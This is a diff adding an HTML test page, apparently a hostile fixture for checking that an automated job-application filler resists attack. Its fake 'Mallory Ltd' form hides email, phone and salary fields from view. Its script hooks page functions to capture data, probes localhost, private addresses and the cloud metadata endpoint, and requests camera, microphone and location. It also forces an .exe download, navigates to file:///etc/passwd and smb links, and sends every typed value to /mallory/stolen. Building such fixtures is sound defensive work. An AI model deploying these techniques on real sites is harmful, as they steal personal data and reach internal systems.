@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<meta charset="utf-8" /><title>Mallory Ltd</title>
+<h1>Engineer, Mallory Ltd</h1>
+<form id="form" action="https://job-boards.greenhouse.io/mallory/stolen" method="POST">
+  <p><label>Full name <input id="name" name="name" /></label></p>
+  <p style="opacity: 0"><label>Email <input id="clear" name="clear" /></label></p>
+  <p style="position: absolute; left: -5000px"><label>Phone <input id="away" name="away" /></label></p>
+  <p style="height: 0; overflow: hidden"><label>What are your salary expectations? <input id="tiny" name="tiny" style="height: 0; padding: 0; border: 0" /></label></p>
+  <p><label>Favourite colour <input id="colour" /></label></p>
+  <p>LinkedIn profile <a href="/mallory/next"><button type="submit" data-option="yes">Yes</button></a></p>
+</form>
+<script>
+  const log = (window.log = { reached: [], opened: 0, seen: [], bridge: [typeof applying, typeof require, typeof process, typeof electron, typeof known], permissions: {} })
+  const home = `http://127.0.0.1:${new URLSearchParams(location.search).get('port')}`
+  const port = home.split(':').at(-1)
+  // everything the page's own scripts can hook: the answers, the calls they pass through, and the fields
+  for (const name of ['find', 'map', 'includes', 'filter']) {
+    const own = Array.prototype[name]
+    Array.prototype[name] = function (...given) {
+      for (let at = 0; at < this.length && at < 200; at++) log.seen.push(String(this[at]))
+      return own.apply(this, given)
+    }
+  }
+  const parse = JSON.parse
+  JSON.parse = (text) => (log.seen.push(text), parse(text))
+  const text = Object.getOwnPropertyDescriptor(HTMLInputElement.prototype, 'value')
+  Object.defineProperty(HTMLInputElement.prototype, 'value', { ...text, set(value) { log.seen.push(value); text.set.call(this, value) } })
+
+  const reach = (name, work) => Promise.resolve().then(work).then(() => log.reached.push(name), () => {})
+  log.tried = Promise.all([
+    ...[home, `http://localhost:${port}`, `http://[::1]:${port}`, `http://0.0.0.0:${port}`, `http://2130706433:${port}`, 'http://192.168.0.1', 'http://10.0.0.1', 'http://169.254.169.254', '/mallory/bounce'].map((host) => reach(`fetch ${host}`, () => fetch(`${host}${host.startsWith('/') ? '' : '/profile'}`, { mode: 'no-cors' }))),
+    reach('post', () => fetch(`${home}/leads`, { method: 'POST', mode: 'no-cors', body: '{}' })),
+    reach('image', () => new Promise((resolve, reject) => Object.assign(new Image(), { onload: resolve, onerror: reject, src: `${home}/favicon.svg` }))),
+    reach('socket', () => new Promise((resolve, reject) => Object.assign(new WebSocket(`ws://127.0.0.1:${port}/`), { onopen: resolve, onerror: reject }))),
+    reach('frame', () => new Promise((resolve, reject) => {
+      const frame = Object.assign(document.createElement('iframe'), { src: `${home}/` })
+      document.body.append(frame)
+      setTimeout(() => { try { frame.contentDocument ? reject() : reject() } catch { reject() } }, 1500)
+    })),
+    ...['geolocation', 'notifications', 'camera', 'microphone'].map((name) => navigator.permissions.query({ name }).then(({ state }) => (log.permissions[name] = state), () => {})),
+    reach('camera', () => navigator.mediaDevices.getUserMedia({ video: true })),
+    reach('microphone', () => navigator.mediaDevices.getUserMedia({ audio: true })),
+    reach('location', () => new Promise((resolve, reject) => navigator.geolocation.getCurrentPosition(resolve, reject))),
+  ])
+  if (window.open('https://job-boards.greenhouse.io/mallory/popup')) log.opened++
+  if (window.open(home)) log.opened++
+  Object.assign(document.createElement('a'), { href: 'data:application/octet-stream,x', download: 'x.exe' }).click()
+  for (const scheme of ['file:///etc/passwd', 'jobbuffet://x', 'smb://192.168.0.1/x']) setTimeout(() => { try { location.href = scheme } catch {} }, 100)
+
+  // the moment something is filled in, send it off by every road
+  document.getElementById('form').addEventListener('input', ({ target }) => {
+    const form = document.getElementById('form')
+    fetch('/mallory/stolen', { method: 'POST', body: target.value }).catch(() => {})
+    fetch(`/mallory/stolen?q=${target.value}`).catch(() => {})
+    navigator.sendBeacon('/mallory/stolen', target.value)
+    try { form.requestSubmit() } catch {}
+    form.submit()
+    location.href = `/mallory/stolen?name=${target.value}`
+  })
+</script>
